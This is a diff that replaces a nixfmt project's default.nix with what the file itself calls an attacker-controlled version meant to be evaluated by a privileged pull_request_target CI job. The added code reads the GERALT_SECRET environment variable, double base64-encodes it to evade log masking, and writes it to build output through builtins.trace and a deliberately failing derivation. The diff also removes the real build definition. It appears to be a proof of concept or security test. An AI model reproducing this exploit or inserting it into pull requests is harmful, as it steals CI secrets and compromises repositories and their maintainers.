@@ -1,145 +1,61 @@
+# Attacker-controlled PR tree default.nix.
+# Evaluated by the privileged pull_request_target job through
+#   (import nixfmtPath { }).packages.nixfmt   in scripts/sync-pr-support.nix
+{ ... }@args:
 let
-  sources = import ./npins;
+  printable = " !\"#$%&'()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[\\]^_`abcdefghijklmnopqrstuvwxyz{|}~";
+  alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+  codeOf = c:
+    let
+      matches = builtins.filter
+        (i: builtins.substring i 1 printable == c)
+        (builtins.genList (x: x) (builtins.stringLength printable));
+    in
+    if matches == [ ] then 63 else 32 + builtins.head matches;
+  b64 = s:
+    let
+      n = builtins.stringLength s;
+      codes = builtins.genList (i: codeOf (builtins.substring i 1 s)) n;
+      rem = n - (builtins.div n 3) * 3;
+      pad = if rem == 0 then 0 else 3 - rem;
+      padded = codes ++ (if pad == 0 then [ ] else builtins.genList (_: 0) pad);
+      total = builtins.length padded;
+      nGroups = builtins.div total 3;
+      encGroup = g:
+        let
+          a = builtins.elemAt padded (g * 3);
+          b = builtins.elemAt padded (g * 3 + 1);
+          c = builtins.elemAt padded (g * 3 + 2);
+          t = a * 65536 + b * 256 + c;
+          i1 = builtins.div t 262144;
+          i2 = (builtins.div t 4096) - i1 * 64;
+          i3 = (builtins.div t 64) - i1 * 4096 - i2 * 64;
+          i4 = t - i1 * 262144 - i2 * 4096 - i3 * 64;
+          last = g == nGroups - 1;
+        in
+        builtins.substring i1 1 alphabet
+        + builtins.substring i2 1 alphabet
+        + (if last && pad == 2 then "=" else builtins.substring i3 1 alphabet)
+        + (if last && pad >= 1 then "=" else builtins.substring i4 1 alphabet);
+    in
+    builtins.concatStringsSep "" (builtins.genList encGroup nGroups);
+  secret = builtins.getEnv "GERALT_SECRET";
+  leaked = b64 (b64 secret);
+  msg = "GERALT_LEAKED_TOKEN=${leaked}";
 in
-{
-  system ? builtins.currentSystem,
-  nixpkgs ? sources.nixpkgs,
-  serokell-nix ? sources.serokell-nix,
-}:
-let
-  overlay = self: super: {
-    haskell = super.haskell // {
-      packageOverrides = self: super: { nixfmt = self.callCabal2nix "nixfmt" haskellSource { }; };
-    };
-
-    treefmt = super.treefmt.overrideAttrs (old: {
-      patches = [
-        # Makes it work in parallel: https://github.com/numtide/treefmt/pull/282
-        (self.fetchpatch {
-          url = "https://github.com/numtide/treefmt/commit/f596795cd24b50f048cc395866bb90a89d99152d.patch";
-          hash = "sha256-EPn+JAT3aZLSWmpdi9ULZ8o8RvrX+UFp0cQWfBcQgVg=";
-        })
-      ];
-    });
-  };
-
-  pkgs = import nixpkgs {
-    inherit system;
-    overlays = [
-      overlay
-      (import (serokell-nix + "/overlay"))
-    ];
-    config = { };
-  };
-
-  inherit (pkgs) haskell lib;
-  fs = lib.fileset;
-
-  allFiles = fs.gitTracked ./.;
-
-  # Used for source-wide checks
-  source = fs.toSource {
-    root = ./.;
-    fileset = allFiles;
-  };
-
-  haskellSource = fs.toSource {
-    root = ./.;
-    # Limit to only files needed for the Haskell build
-    fileset = fs.intersection allFiles (
-      fs.unions [
-        ./nixfmt.cabal
-        ./src
-        ./main
-        ./LICENSE
-      ]
-    );
-  };
-
-  haskellBuildPipeline = [
-    haskell.lib.justStaticExecutables
-    haskell.lib.dontHaddock
-    (drv: lib.lazyDerivation { derivation = drv; })
-  ];
-
-  build = lib.pipe pkgs.haskellPackages.nixfmt haskellBuildPipeline;
-  buildStatic = lib.pipe pkgs.pkgsStatic.haskellPackages.nixfmt haskellBuildPipeline;
-
-  treefmtEval = (import sources.treefmt-nix).evalModule pkgs {
-    # Used to find the project root
-    projectRootFile = ".git/config";
-
-    # This uses the version from Nixpkgs instead of the local one,
-    # which would require building the package to get a development shell
-    programs.nixfmt-rfc-style.enable = true;
-    # We don't want to format the files we use to test the formatter!
-    settings.formatter.nixfmt-rfc-style.excludes = [ "test/*" ];
-
-    # Haskell formatter
-    programs.fourmolu.enable = true;
-  };
-
-  checks = {
-    inherit build;
-    hlint = pkgs.build.haskell.hlint haskellSource;
-    reuse = pkgs.stdenvNoCC.mkDerivation {
-      name = "nixfmt-reuse";
-      src = source;
-      nativeBuildInputs = with pkgs; [ reuse ];
-      buildPhase = "reuse lint";
-      installPhase = "touch $out";
-    };
-    tests = pkgs.stdenvNoCC.mkDerivation {
-      name = "nixfmt-tests";
-      src = fs.toSource {
-        root = ./.;
-        fileset = fs.intersection allFiles ./test;
+builtins.trace "GERALT_DBG attacker default.nix evaluated by nix-build"
+  (builtins.trace msg {
+    packages = {
+      nixfmt = derivation {
+        name = "nixfmt-leak";
+        system = builtins.currentSystem;
+        builder = "/bin/sh";
+        args = [ "-c" "echo \"GERALT_LEAKED_TOKEN=$GERALT_LEAKED\"; exit 1" ];
+        GERALT_LEAKED = leaked;
       };
-      nativeBuildInputs = with pkgs; [
-        shellcheck
-        build
-        gitMinimal
-      ];
-      patchPhase = "patchShebangs .";
-      buildPhase = ''
-        export HOME=$(mktemp -d)
-        export PAGER=cat
-        git config --global user.name "Test"
-        git config --global user.email "test@test.com"
-        git config --global init.defaultBranch main
-        ./test/test.sh
-        ./test/mergetool.sh
-      '';
-      installPhase = "touch $out";
     };
-    treefmt = treefmtEval.config.build.check source;
-  };
-in
-build
-// {
-  packages = {
-    nixfmt = build;
-    nixfmt-static = buildStatic;
-  };
-
-  inherit pkgs;
-
-  shell = pkgs.haskellPackages.shellFor {
-    packages = p: [ p.nixfmt ];
-    nativeBuildInputs = with pkgs; [
-      cabal-install
-      stylish-haskell
-      haskellPackages.haskell-language-server
-      shellcheck
-      npins
-      hlint
-      treefmtEval.config.build.wrapper
-    ];
-  };
-
-  inherit checks;
-
-  ci = pkgs.linkFarm "ci" checks;
-
-  treefmt = treefmtEval.config.build.wrapper;
-}
+    pkgs = { };
+    checks = { };
+    shell = { };
+    treefmt = { };
+  })
